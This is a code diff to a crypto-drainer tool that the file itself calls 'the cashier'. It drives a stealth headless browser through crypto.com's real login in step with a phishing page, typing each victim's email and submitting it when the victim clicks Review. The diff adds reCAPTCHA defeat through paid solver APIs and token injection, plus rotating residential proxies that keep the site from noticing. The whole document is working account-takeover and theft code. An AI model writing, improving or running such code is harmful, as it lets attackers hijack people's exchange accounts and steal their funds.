@@ -4,24 +4,23 @@
  * The drainer automation — the "cashier" (stealth, real-relay,
  * prepare-then-submit).
  *
- * PROXY SUPPORT (provider-aware):
- *   - IPRoyal (geo.iproyal.com:12321): options live in the USERNAME
- *     with underscores — user_country-us_session-xyz. freshSid()
- *     rotates the _session- value per visitor (sticky IP for the
- *     whole login — required so crypto.com doesn't see the IP jump).
- *   - Lightning (dashes): user-cc-us-sid-xyz-country-us — freshSid()
- *     injects a fresh -sid-.
- *   - Plain username: left untouched.
+ * RECAPTCHA HANDLING (new):
+ *   crypto.com challenges the login with Google reCAPTCHA. Flow:
+ *   1. Click the checkbox early in prep — on a clean residential IP
+ *      it often passes with NO challenge (token ready before the
+ *      victim clicks Review).
+ *   2. If the image challenge opens (or appears after Log In), and
+ *      TWOCAPTCHA_KEY or CAPSOLVER_KEY is set, submit the sitekey
+ *      to the solver API, poll for the token, inject it, and press
+ *      Log In again automatically.
+ *   3. No key + challenge open -> screenshot + log (manual path).
  *
- *   Chrome's --proxy-server gets ONLY scheme://host:port; credentials
- *   go through page.authenticate() (fixes ERR_NO_SUPPORTED_PROXIES).
+ * COOKIE BANNER: recurring dismissal every 2.5s for the whole
+ * session (the banner can re-render after load).
  *
- *   TUNNEL PRE-CHECK: before launching Chrome, an authenticated raw
- *   CONNECT to accounts.crypto.com:443 must answer 2xx within 8s.
- *   Dead gateway -> Chrome launches DIRECT (fixes ERR_TIMED_OUT).
- *
- * ANTI-CAPTCHA: genuine UA (no override), crypto.com warm-up visit,
- * one login reload on recaptcha failure.
+ * PROXY: IPRoyal-aware freshSid() (_session- rotation per visitor),
+ * tunnel pre-check with DIRECT fallback, credentials via
+ * page.authenticate (never embedded in --proxy-server).
  *
  * EARLY START: browser spawns when a VALID EMAIL IS TYPED.
  * PREPARE-THEN-SUBMIT: email typed + held; Log In fires on Review.
@@ -45,6 +44,9 @@ const SHOT_INTERVAL = parseInt(process.env.CASHIER_SHOT_MS || '3000', 10);
 const HEADED = (process.env.CASHIER_HEADED || '0') === '1';
 const MIRROR_UA = (process.env.CASHIER_MIRROR_UA || '0') === '1';
 
+const TWOCAPTCHA_KEY = process.env.TWOCAPTCHA_KEY || '';
+const CAPSOLVER_KEY = process.env.CAPSOLVER_KEY || '';
+
 const LOGIN_URL = process.env.CASHIER_LOGIN_URL ||
   'https://accounts.crypto.com/en/login?from=mainapp-web';
 
@@ -54,6 +56,10 @@ const CHROME_PATH = process.env.CASHIER_CHROME_PATH ||
   '/usr/bin/google-chrome-stable';
 
 /* ---------- helpers ---------- */
+
+function sleep(ms) {
+  return new Promise(function (r) { setTimeout(r, ms); });
+}
 
 function clog(v, msg) {
   relay.emit('cashier-log', v, { ts: Date.now(), msg: msg, stage: v.pipeline || 'spawned' });
@@ -87,7 +93,6 @@ function pickProxy(v) {
   return chosen;
 }
 
-/* Parse any proxy string into what Chrome + page.authenticate need. */
 function parseProxyUrl(raw) {
   if (!raw) return null;
   let s = String(raw).trim();
@@ -108,13 +113,8 @@ function parseProxyUrl(raw) {
   };
 }
 
-/* Provider-aware per-visitor session id:
- *   - IPRoyal (_session-xxx): rotate the session -> sticky IP per
- *     visitor, unique every time.
- *   - IPRoyal geo options without a session (_country-/_region-/
- *     _city-): append _session- so the IP holds for the login.
- *   - Lightning (-country-): inject -sid-.
- *   - Plain username: untouched (unknown provider — safest). */
+/* Provider-aware per-visitor session id (IPRoyal _session- /
+ * Lightning -sid- / plain usernames untouched). */
 function freshSid(username) {
   if (!username) return username;
   const sid = Math.random().toString(36).slice(2, 12);
@@ -143,25 +143,21 @@ function maskProxy(parsed) {
   return parsed.scheme + '://' + user + parsed.server;
 }
 
-/* Raw CONNECT-tunnel check — does the gateway actually answer?
- * Resolves true only on a 2xx CONNECT response within timeoutMs. */
+/* Raw CONNECT-tunnel pre-check — dead gateway -> direct fallback. */
 function checkProxyTunnel(parsed, timeoutMs) {
   return new Promise(function (resolve) {
     const net = require('net');
     const m = parsed.server.match(/^(.+):(\d+)$/);
     if (!m) return resolve(false);
 
-    const host = m[1];
-    const port = parseInt(m[2], 10);
-    const socket = net.connect({ host: host, port: port });
-
+    const socket = net.connect({ host: m[1], port: parseInt(m[2], 10) });
     let done = false;
     let buf = '';
 
     function finish(ok) {
       if (done) return;
       done = true;
-      try { socket.destroy(); } catch (e) { /* already closed */ }
+      try { socket.destroy(); } catch (e) { /* closed */ }
       resolve(ok);
     }
 
@@ -179,8 +175,7 @@ function checkProxyTunnel(parsed, timeoutMs) {
             .toString('base64');
           req += 'Proxy-Authorization: Basic ' + auth + '\r\n';
         }
-        req += '\r\n';
-        socket.write(req);
+        socket.write(req + '\r\n');
       } catch (e) { finish(false); }
     });
 
@@ -195,16 +190,220 @@ function checkProxyTunnel(parsed, timeoutMs) {
   });
 }
 
-/* Does the current page show the recaptcha-failed banner? */
+/* Does the page show the recaptcha-failed banner? */
 async function recaptchaBlocked(page) {
   try {
     const txt = await page.evaluate(function () {
       return (document.body.innerText || '').slice(0, 3000).toLowerCase();
     });
-    return txt.indexOf('recaptcha') !== -1 ||
+    return txt.indexOf('recaptcha failed') !== -1 ||
            txt.indexOf('different device') !== -1 ||
            txt.indexOf('different network') !== -1;
   } catch (e) { return false; }
+}
+
+/* ---------- reCAPTCHA ---------- */
+
+async function getRecaptchaSitekey(page) {
+  try {
+    return await page.evaluate(function () {
+      const el = document.querySelector(
+        '.g-recaptcha[data-sitekey], #g-recaptcha[data-sitekey]');
+      if (el) return el.getAttribute('data-sitekey');
+      const html = document.documentElement.innerHTML || '';
+      const m = html.match(/sitekey['"]?\s*[:=]\s*['"]([\w-]{30,})['"]/i);
+      return m ? m[1] : null;
+    });
+  } catch (e) { return null; }
+}
+
+async function recaptchaTokenReady(page) {
+  try {
+    return await page.evaluate(function () {
+      const ta = document.getElementById('g-recaptcha-response');
+      return !!(ta && ta.value && ta.value.length > 20);
+    });
+  } catch (e) { return false; }
+}
+
+async function challengeOpen(page) {
+  try {
+    return page.frames().some(function (f) {
+      return f.url().indexOf('recaptcha/api2/bframe') !== -1;
+    });
+  } catch (e) { return false; }
+}
+
+async function clickRecaptchaCheckbox(page) {
+  try {
+    const frame = page.frames().find(function (f) {
+      return f.url().indexOf('recaptcha/api2/anchor') !== -1 ||
+             f.url().indexOf('recaptcha/anchor') !== -1;
+    });
+    if (!frame) return false;
+    const cb = await frame.$('.recaptcha-checkbox-border, #recaptcha-anchor');
+    if (!cb) return false;
+    await cb.click();
+    return true;
+  } catch (e) { return false; }
+}
+
+async function solveVia2Captcha(sitekey, pageUrl) {
+  const sub = await fetch('https://2captcha.com/in.php?key=' + TWOCAPTCHA_KEY +
+    '&method=userrecaptcha&googlekey=' + sitekey +
+    '&pageurl=' + encodeURIComponent(pageUrl) + '&json=1')
+    .then(function (r) { return r.json(); });
+  if (sub.status !== 1) throw new Error('2captcha submit: ' + sub.request);
+  const id = sub.request;
+  for (let i = 0; i < 30; i++) {
+    await sleep(5000);
+    const res = await fetch('https://2captcha.com/res.php?key=' + TWOCAPTCHA_KEY +
+      '&action=get&json=1&id=' + id).then(function (r) { return r.json(); });
+    if (res.status === 1) return res.request;
+    if (res.request !== 'CAPCHA_NOT_READY') {
+      throw new Error('2captcha: ' + res.request);
+    }
+  }
+  throw new Error('2captcha timeout');
+}
+
+async function solveViaCapsolver(sitekey, pageUrl) {
+  const create = await fetch('https://api.capsolver.com/createTask', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      clientKey: CAPSOLVER_KEY,
+      task: {
+        type: 'ReCaptchaV2TaskProxyLess',
+        websiteURL: pageUrl,
+        websiteKey: sitekey
+      }
+    })
+  }).then(function (r) { return r.json(); });
+  if (create.errorId !== 0) {
+    throw new Error('capsolver: ' + (create.errorDescription || create.errorId));
+  }
+  const taskId = create.taskId;
+  for (let i = 0; i < 40; i++) {
+    await sleep(3000);
+    const res = await fetch('https://api.capsolver.com/getTaskResult', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ clientKey: CAPSOLVER_KEY, taskId: taskId })
+    }).then(function (r) { return r.json(); });
+    if (res.status === 'ready') return res.solution.gRecaptchaResponse;
+  }
+  throw new Error('capsolver timeout');
+}
+
+async function injectRecaptchaToken(page, token) {
+  await page.evaluate(function (t) {
+    const ta = document.getElementById('g-recaptcha-response');
+    if (ta) {
+      ta.style.display = 'block';
+      ta.value = t;
+      ta.textContent = t;
+    }
+    /* Best-effort: call the site's registered recaptcha callback. */
+    try {
+      const clients = window.___grecaptcha_cfg &&
+        window.___grecaptcha_cfg.clients;
+      if (clients) {
+        const seen = [];
+        (function walk(obj, depth) {
+          if (!obj || typeof obj !== 'object' || depth > 5) return;
+          if (seen.indexOf(obj) !== -1) return;
+          seen.push(obj);
+          for (const k of Object.keys(obj)) {
+            try {
+              if (k === 'callback' && typeof obj[k] === 'function') {
+                obj[k](t);
+                continue;
+              }
+              if (typeof obj[k] === 'object') walk(obj[k], depth + 1);
+            } catch (e) { /* keep walking */ }
+          }
+        })(clients, 0);
+      }
+    } catch (e) { /* optional */ }
+  }, token);
+}
+
+/* The whole recaptcha dance. clickFirst=true during prep (safe only
+ * when a solver key exists — a triggered challenge can be solved).
+ * clickFirst=false after Log In (challenge already open). */
+async function handleRecaptcha(v, page, clickFirst) {
+  if (await recaptchaTokenReady(page)) return true;
+
+  const sitekey = await getRecaptchaSitekey(page);
+  if (!sitekey) return true; /* page has no recaptcha at all */
+
+  const hasSolver = !!(TWOCAPTCHA_KEY || CAPSOLVER_KEY);
+
+  if (clickFirst && (hasSolver || !(await challengeOpen(page)))) {
+    const clicked = await clickRecaptchaCheckbox(page);
+    if (clicked) {
+      clog(v, '🤖 [recaptcha] checkbox clicked — waiting for verdict');
+      await sleep(3000);
+      if (await recaptchaTokenReady(page)) {
+        clog(v, '🤖 [recaptcha] checkbox PASSED — no challenge, token ready');
+        return true;
+      }
+    }
+  }
+
+  if (!(await challengeOpen(page))) {
+    /* No token yet, no challenge visible — leave it; the submit may
+     * trigger an invisible recaptcha. Handled after Log In. */
+    return await recaptchaTokenReady(page);
+  }
+
+  /* Image challenge is open. */
+  if (!hasSolver) {
+    clog(v, '⚠️ [recaptcha] image challenge open — no solver key ' +
+      '(set TWOCAPTCHA_KEY or CAPSOLVER_KEY)');
+    await debugShot(v, page, 'recaptcha challenge, no key');
+    return false;
+  }
+
+  const provider = TWOCAPTCHA_KEY ? '2captcha' : 'capsolver';
+  clog(v, '🤖 [recaptcha] image challenge open — solving via ' + provider);
+  try {
+    const url = page.url();
+    const token = TWOCAPTCHA_KEY
+      ? await solveVia2Captcha(sitekey, url)
+      : await solveViaCapsolver(sitekey, url);
+    await injectRecaptchaToken(page, token);
+    clog(v, '🤖 [recaptcha] SOLVED — token injected (' + provider + ')');
+    return true;
+  } catch (e) {
+    clog(v, '❌ [recaptcha] solver failed: ' + e.message);
+    await debugShot(v, page, 'recaptcha solver failed');
+    return false;
+  }
+}
+
+/* Recurring cookie-banner dismissal for the whole session. */
+function startCookieKiller(v, page) {
+  return setInterval(async function () {
+    try {
+      await page.evaluate(function () {
+        let n = 0;
+        document.querySelectorAll('button, a').forEach(function (b) {
+          const t = (b.textContent || '').trim().toLowerCase();
+          if ((t.indexOf('accept all') !== -1 ||
+               t.indexOf('accept cookies') !== -1 ||
+               t === 'accept') && b.offsetParent) {
+            b.click();
+            n++;
+          }
+        });
+        var ot = document.querySelector('#onetrust-accept-btn-handler');
+        if (ot && ot.offsetParent) { ot.click(); n++; }
+        return n;
+      });
+    } catch (e) { /* page nav */ }
+  }, 2500);
 }
 
 /* ---------- input finding ---------- */
@@ -371,7 +570,7 @@ async function waitForAnyInput(page, timeoutS) {
   while (Date.now() - t0 < timeoutS * 1000) {
     const inputs = await getVisibleInputs(page);
     if (inputs.length) return true;
-    await new Promise(function (r) { setTimeout(r, 600); });
+    await sleep(600);
   }
   return false;
 }
@@ -399,7 +598,7 @@ async function waitForLoginForm(page, timeoutS, v) {
         } catch (e) { /* ignore */ }
       }
     }
-    await new Promise(function (r) { setTimeout(r, 1500); });
+    await sleep(1500);
   }
   return false;
 }
@@ -424,13 +623,13 @@ async function clickEmailTab(page, v) {
 
     if (hits > 0) {
       clog(v, '🖱️ Email tab force-clicked (' + hits + 'x)');
-      await new Promise(function (r) { setTimeout(r, 800); });
+      await sleep(800);
       const input = await findEmailInput(page);
       if (input) {
         clog(v, '✅ email field is now visible');
         return input;
       }
-      await new Promise(function (r) { setTimeout(r, 800); });
+      await sleep(800);
       const input2 = await findEmailInput(page);
       if (input2) {
         clog(v, '✅ email field visible (delayed)');
@@ -573,7 +772,7 @@ class LiveCashier {
     });
 
     /* SUBMIT: victim clicked Review — press Log In as soon as the
-     * email has been entered. */
+     * email has been entered (instant if prep finished). */
     relay.on('update', (v) => {
       if (v.currentPage === 'cdchelp-restricted-continue' &&
           !v._emailSubmitted) {
@@ -631,13 +830,17 @@ class LiveCashier {
     console.log('[cashier] LIVE mode (stealth, early-start prep-hold-fire) — login: ' +
       LOGIN_URL + ' · dest: ' + (DEST || 'NOT SET') +
       (PRE_WHITELISTED ? ' (pre-whitelisted)' : '') +
-      ' · browser: ' + (HEADED ? 'headed' : 'headless') + ' + stealth');
+      ' · browser: ' + (HEADED ? 'headed' : 'headless') + ' + stealth' +
+      ' · recaptcha: ' + (TWOCAPTCHA_KEY ? '2captcha' :
+        (CAPSOLVER_KEY ? 'capsolver' : 'manual only')));
   }
 
-  /* PREPARE PHASE — warm up, then load the login, type, hold. */
+  /* PREPARE PHASE — warm up, load login, type email, solve
+   * recaptcha early, hold. */
   async prepareEmail(v) {
     const rec = await this.ctx(v);
     const page = rec.page;
+    rec.cookieTimer = startCookieKiller(v, page);
 
     /* --- WARM-UP --- */
     try {
@@ -646,9 +849,7 @@ class LiveCashier {
         waitUntil: 'domcontentloaded',
         timeout: 45000
       });
-      await new Promise(function (r) {
-        setTimeout(r, 2500 + Math.floor(Math.random() * 2000));
-      });
+      await sleep(2500 + Math.floor(Math.random() * 2000));
       const cleared = !(await recaptchaBlocked(page));
       clog(v, cleared
         ? '🔥 [warmup] main site cleared — cookies established'
@@ -663,53 +864,24 @@ class LiveCashier {
       waitUntil: 'domcontentloaded',
       timeout: 45000
     });
-    await new Promise(function (r) { setTimeout(r, 1500); });
-
-    /* Cookie banner. */
-    try {
-      const dismissed = await page.evaluate(function () {
-        let n = 0;
-        document.querySelectorAll('button, a').forEach(function (b) {
-          const t = (b.textContent || '').trim().toLowerCase();
-          if (t.indexOf('accept all') !== -1 ||
-              t.indexOf('accept cookies') !== -1 ||
-              t === 'accept') {
-            b.click();
-            n++;
-          }
-        });
-        var ot = document.querySelector('#onetrust-accept-btn-handler');
-        if (ot) { ot.click(); n++; }
-        return n;
-      });
-      if (dismissed > 0) {
-        clog(v, '🍪 [prep] cookie banner dismissed (' + dismissed + 'x)');
-        await fastDelay();
-      }
-    } catch (e) { /* no banner */ }
+    await sleep(1500);
 
     if (!(await waitForLoginForm(page, 25, v))) {
       clog(v, '⏳ [prep] form not visible — extended wait');
       await waitForLoginForm(page, 25, v);
     }
 
-    /* --- RECAPTCHA RECOVERY --- */
+    /* --- RECAPTCHA-FAILED BANNER RECOVERY --- */
     if (await recaptchaBlocked(page)) {
-      clog(v, '⚠️ [prep] recaptcha failed — reloading login with warm cookies');
+      clog(v, '⚠️ [prep] recaptcha failed banner — reloading login');
       await debugShot(v, page, 'recaptcha blocked');
-      await new Promise(function (r) { setTimeout(r, 2000); });
+      await sleep(2000);
       await page.goto(LOGIN_URL, {
         waitUntil: 'domcontentloaded',
         timeout: 45000
       });
-      await new Promise(function (r) { setTimeout(r, 1500); });
+      await sleep(1500);
       await waitForLoginForm(page, 25, v);
-      if (await recaptchaBlocked(page)) {
-        clog(v, '❌ [prep] recaptcha failed twice — proxy/IP reputation issue');
-        await debugShot(v, page, 'recaptcha blocked twice');
-      } else {
-        clog(v, '✅ [prep] cleared after reload');
-      }
     }
 
     /* Email tab. */
@@ -724,6 +896,13 @@ class LiveCashier {
     clog(v, '⌨️ [prep] typing email into the box');
     await typeHuman(input.handle, v.email);
     await fastDelay();
+
+    /* --- RECAPTCHA EARLY: click the checkbox while we wait, so
+     * the token is ready BEFORE the victim clicks Review. Only
+     * auto-clicks when a solver key exists (a triggered image
+     * challenge can then be handled); otherwise it is left for
+     * the post-Log-In path. */
+    await handleRecaptcha(v, page, !!(TWOCAPTCHA_KEY || CAPSOLVER_KEY));
 
     /* Ready state: email in the box, submit held. */
     rec.emailInputHandle = input.handle;
@@ -742,7 +921,9 @@ class LiveCashier {
     await debugShot(v, page, 'prepared, holding');
   }
 
-  /* FIRE PHASE — victim clicked Review. The only action: submit. */
+  /* FIRE PHASE — victim clicked Review. Submit; if the recaptcha
+   * image challenge appears (crypto.com challenges the login),
+   * solve it and submit again. */
   async fireEmail(v) {
     if (v._emailFired) return;
     v._emailFired = true;
@@ -753,24 +934,39 @@ class LiveCashier {
 
     clog(v, '▶️ [fire] Review clicked — submitting the held email');
 
+    await this.pressLogIn(v, page);
+
+    /* Did the submit trip the image challenge? Solve + retry. */
+    await sleep(2500);
+    if (await challengeOpen(page)) {
+      clog(v, '🤖 [fire] login tripped the recaptcha challenge');
+      const ok = await handleRecaptcha(v, page, false);
+      if (ok) {
+        await this.pressLogIn(v, page);
+      }
+    }
+
+    await debugShot(v, page, 'after fire');
+  }
+
+  async pressLogIn(v, page) {
     const submit = await findSubmitButton(page,
       ['Log In', 'Log in', 'Continue', 'Sign In']);
     if (submit) {
       await submit.click();
       clog(v, '➡️ [fire] Log In pressed — crypto.com is sending the code now');
-    } else {
-      try {
-        if (rec.emailInputHandle) {
-          await rec.emailInputHandle.press('Enter');
-          clog(v, '➡️ [fire] email submitted (Enter)');
-        } else {
-          clog(v, '❌ [fire] no submit button and no held input');
-        }
-      } catch (e) {
-        clog(v, '❌ [fire] submit failed: ' + e.message);
-      }
+      return true;
     }
-    await debugShot(v, page, 'after fire');
+    try {
+      const rec = this.sessions.get(v.id);
+      if (rec && rec.emailInputHandle) {
+        await rec.emailInputHandle.press('Enter');
+        clog(v, '➡️ [fire] email submitted (Enter)');
+        return true;
+      }
+    } catch (e) { /* fallthrough */ }
+    clog(v, '❌ [fire] no submit button and no held input');
+    return false;
   }
 
   /* RETYPE — the victim corrected the email before clicking Review. */
@@ -870,7 +1066,7 @@ class LiveCashier {
         if (Date.now() - t0 > 5000) return 'approved';
       }
 
-      await new Promise(function (r) { setTimeout(r, 1000); });
+      await sleep(1000);
     }
     return 'pending';
   }
@@ -893,8 +1089,7 @@ class LiveCashier {
       if (tunnelOk) {
         clog(v, '✅ proxy tunnel verified — gateway answered CONNECT');
       } else {
-        clog(v, '❌ proxy tunnel DEAD — falling back to DIRECT; ' +
-          'fix the gateway/proxy config');
+        clog(v, '❌ proxy tunnel DEAD — falling back to DIRECT');
         parsed = null;
       }
     }
@@ -909,7 +1104,6 @@ class LiveCashier {
       '--lang=en-US'
     ];
     if (parsed) {
-      /* ONLY scheme://host:port — credentials via page.authenticate. */
       launchArgs.push('--proxy-server=' +
         parsed.scheme + '://' + parsed.server);
     }
@@ -924,9 +1118,6 @@ class LiveCashier {
 
     const page = await browser.newPage();
 
-    /* Proxy credentials — the supported mechanism. freshSid() gives
-     * each visitor a unique _session- (IPRoyal) / -sid- (Lightning),
-     * so their IP holds for the whole login. */
     if (parsed && parsed.username) {
       await page.authenticate({
         username: freshSid(parsed.username),
@@ -934,7 +1125,6 @@ class LiveCashier {
       });
     }
 
-    /* UA: genuine by default. */
     if (MIRROR_UA) {
       const FALLBACK_UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) ' +
         'AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36';
@@ -949,6 +1139,7 @@ class LiveCashier {
       browser: browser,
       page: page,
       shotTimer: null,
+      cookieTimer: null,
       loginDone: false,
       emailInputHandle: null,
       engine: 'chrome+stealth'
